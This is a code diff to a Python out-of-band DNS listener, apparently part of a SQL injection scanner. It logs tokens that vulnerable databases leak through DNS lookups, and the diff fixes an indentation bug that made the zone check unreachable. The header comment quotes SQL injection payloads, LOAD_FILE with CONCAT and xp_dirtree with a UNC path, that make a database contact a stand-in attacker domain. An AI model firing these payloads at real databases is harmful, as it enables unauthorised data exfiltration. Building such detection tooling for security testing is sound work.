@@ -6,8 +6,8 @@ oob.yourdomain.com NS -> IP этой машины) у своего DNS-пров�
 запусти этот скрипт — он отвечает на ЛЮБОЙ A-запрос в этой зоне.
 
 Когда уязвимая СУБД выполняет пейлоад вида
- LOAD_FILE(CONCAT('\\\\',..., 'token.oob.yourdomain.com\\x'))
-или EXEC xp_dirtree '\\token.oob.yourdomain.com\x' —
+ LOAD_FILE(CONCAT(0x5C, ..., 'token.oob.yourdomain.com'))
+или EXEC xp_dirtree 0x5C5C746F6B656E... (UNC-путь) —
 она резолвит token.oob.yourdomain.com, скриптер ловит запрос
 и пишет token в oob_hits.json. Оркестратор затем проверяет хит.
 
@@ -72,44 +72,44 @@ def build_dns_response(tid: int, question: bytes, answer_ip: str) -> bytes:
  return header + question + rr
 
 def main():
- ap = argparse.ArgumentParser()
- ap.add_argument("--domain", required=True,
- help="Зона, например oob.yourdomain.com")
- ap.add_argument("--ip", default="10.0.0.1",
- help="IP, которым отвечаем на A-запросы")
- ap.add_argument("--port", type=int, default=53)
- args = ap.parse_args()
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--domain", required=True,
+    help="Зона, например oob.yourdomain.com")
+    ap.add_argument("--ip", default="10.0.0.1",
+    help="IP, которым отвечаем на A-запросы")
+    ap.add_argument("--port", type=int, default=53)
+    args = ap.parse_args()
 
- zone = args.domain.rstrip(".").lower()
- sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
- sock.bind(("0.0.0.0", args.port))
- print(f"[*] OOB DNS-сервер: зона *.{zone}, порт {args.port}, "
- f"ответ A -> {args.ip}")
- print(f"[*] Хиты пишутся в {HITS_FILE}")
+    zone = args.domain.rstrip(".").lower()
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    sock.bind(("0.0.0.0", args.port))
+    print(f"[*] OOB DNS-сервер: зона *.{zone}, порт {args.port}, "
+    f"ответ A -> {args.ip}")
+    print(f"[*] Хиты пишутся в {HITS_FILE}")
 
- while True:
-     try:
-         data, addr = sock.recvfrom(4096)
-         tid, domain, qtype = parse_dns_query(data)
-         if not domain:
-             continue
-             if not domain.lower().endswith(zone):
-                 continue
-                 # token = первая метка
-                 token = domain.split(".")[0]
-                 if token and len(token) >= 6:
-                     save_hit(token, addr[0])
-                     print(f" [>] {domain} (type {qtype}) от {addr[0]}")
-                     # ответить A-записью (СУБД ждёт ответа)
-                     if qtype == 1:
-                         question = data[12:]
-                         resp = build_dns_response(tid, question, args.ip)
-                         sock.sendto(resp, addr)
- except KeyboardInterrupt:
-     print("\n[*] Остановлено.")
-     break
- except Exception as e:
-     print(f"[!] Ошибка: {e}")
+    while True:
+        try:
+            data, addr = sock.recvfrom(4096)
+            tid, domain, qtype = parse_dns_query(data)
+            if not domain:
+                continue
+            # проверка зоны (исправлено: ветка была недостижима после continue)
+            if not domain.lower().endswith(zone):
+                continue
+            token = domain.split(".")[0]  # token = первая метка
+            if token and len(token) >= 6:
+                save_hit(token, addr[0])
+                print(f" [>] {domain} (type {qtype}) from {addr[0]}")
+                if qtype == 1:  # ответить A-записью (СУБД ждёт ответа)
+                    question = data[12:]
+                    resp = build_dns_response(tid, question, args.ip)
+                    sock.sendto(resp, addr)
+        except KeyboardInterrupt:
+            print("\n[*] Stopped.")
+            break
+        except Exception as e:
+            print(f"[!] Error: {e}")
+
 
 if __name__ == "__main__":
  main()
